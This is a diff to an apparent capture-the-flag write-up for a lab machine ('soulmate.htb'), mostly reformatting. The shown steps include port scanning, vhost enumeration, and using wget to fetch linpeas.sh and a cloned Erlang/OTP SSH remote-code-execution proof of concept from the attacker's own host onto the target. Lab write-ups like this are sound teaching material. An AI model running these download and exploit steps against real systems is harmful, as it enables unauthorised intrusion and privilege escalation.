@@ -151,37 +151,35 @@ wget [http://10.10.14.22:8000/cve-2025-32433.py
 
 ```bash
 sudo nmap -p- -sC -sV -T4 10.129.231.23
-		find :
-				"ssh" on port 22 
-				"http" on port 80 with URL
-									http://soulmate.htb/ 
-				os been 'Ubonto'
+find :
+ "ssh" on port 22 
+ "http" on port 80 with URL
+   http://soulmate.htb/ 
+ os been 'Ubonto'
 ```
 
 ### assign URL with machine Ip
 
 ```bash
 sudo nano /etc/hosts
-		adding: 
-		10.129.231.23            soulmate. htb
+adding: 
+10.129.231.23            soulmate. htb
 ```
 
 ### scan the website manual then using gobuster
 
 ```bash
 gobuster vhost -u [http://soulmate.htb](http://soulmate.htb/) -w /usr/share/wordlists/dirb/common.txt --append-domain -t 150
-
-			important result:
-			ftp.soulmate.htb
+important result:
+ ftp.soulmate.htb
 ```
 
 ### assign FTP URL with machine Ip
 
 ```bash
 sudo nano /etc/hosts
-
-		adding: 
-		10.129.231.23            ftp.soulmate. htb
+adding: 
+ 10.129.231.23            ftp.soulmate. htb
 ```
 
 ### inspect by burp suet
@@ -246,7 +244,7 @@ python3 -m http.server 8000
 wget [http://10.10.14.17:8000/linpeas.sh
 |
 |
-|](http://10.10.14.17:8000/linpeas.sh)
+|(http://10.10.14.17:8000/linpeas.sh)
 [linpeas.sh](http://linpeas.sh/)          100%[===================>] 828.43K   463KB/s    in 1.8s
 chmod +x [linpeas.sh](http://linpeas.sh/)
 ./linpeas.sh
@@ -315,7 +313,7 @@ search for this vulnerability
 ### from my terminal
 
 ```bash
-sudo git clone https://github.com/omer-efe-curkus/CVE-2025-32433-Erlang-OTP-SSH-RCE-PoC.git
+ sudo git clone https://github.com/omer-efe-curkus/CVE-2025-32433-Erlang-OTP-SSH-RCE-PoC.git
 
 ┌─[sniper@spades]─[~/CVE-2025-31161/CVE-2025-32433-Erlang-OTP-SSH-RCE-PoC]
 └──╼ $python3 -m http.server 8000
@@ -327,7 +325,7 @@ sudo git clone https://github.com/omer-efe-curkus/CVE-2025-32433-Erlang-OTP-SSH-
 wget [http://10.10.14.22:8000/cve-2025-32433.py
 |
 |
-|](http://10.10.14.22:8000/cve-2025-32433.py)
+|(http://10.10.14.22:8000/cve-2025-32433.py)
 [cve-2025-32433.py](http://cve-2025-32433.py/)          100%[=======================================>]   7.98K  --.-KB/s    in 0.002s
 ```
 
